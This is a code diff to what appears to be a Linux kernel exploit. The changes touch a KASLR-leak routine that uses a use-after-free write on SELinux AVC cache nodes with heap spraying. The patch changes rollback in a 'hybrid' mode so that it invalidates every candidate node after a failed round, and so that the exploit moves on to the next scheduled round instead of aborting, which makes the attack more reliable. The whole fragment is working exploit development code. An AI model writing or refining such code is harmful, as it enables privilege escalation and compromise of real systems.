@@ -6691,14 +6691,23 @@ static int kaslr_leak_checked(unsigned long long *worker_out,
                 break;
             {
                 int inv_ok = 0, inv_need = 0, inv_fail = 0;
+                int inv_patched = 0;
 
                 for (int k = 0; k < active_n; k++)
                     if (patched[k])
+                        inv_patched++;
+                /* In hybrid mode every candidate from the failed round must
+                 * leave the AVC cache, including one whose flag store never
+                 * landed (for example a pre-trigger reclaim failure).
+                 * Otherwise the next B trigger hits the cached denied
+                 * decision and cannot yield a fresh avc_node for round 2. */
+                for (int k = 0; k < active_n; k++)
+                    if (hybrid || patched[k])
                         inv_need++;
-                printf("[avc] round=%d failed; rollback patched=%d\n",
-                       round + 1, inv_need);
+                printf("[avc] round=%d failed; rollback patched=%d "
+                       "candidates=%d\n", round + 1, inv_patched, inv_need);
                 for (int k = 0; k < active_n; k++) {
-                    if (!patched[k])
+                    if (!(hybrid || patched[k]))
                         continue;
                     if (avc_candidate_guard(active[k], "invalidate") != 0 ||
                         avc_direct_uaf_write_syn(active[k], spray_n,
@@ -6714,12 +6723,15 @@ static int kaslr_leak_checked(unsigned long long *worker_out,
                     printf("[avc] invalidated node=%#llx key fields\n",
                            (unsigned long long)active[k]);
                 }
-                printf("[avc] rollback invalidated %d/%d patched node(s)\n",
+                printf("[avc] rollback invalidated %d/%d node(s)\n",
                        inv_ok, inv_need);
-                if (inv_fail || wfail) {
+                if (inv_fail || (wfail && !hybrid)) {
                     avc_fatal = 1;
                     break;
                 }
+                if (wfail)
+                    printf("[*] avc: hybrid round failed; continuing to "
+                           "next scheduled round\n");
             }
         }
     }
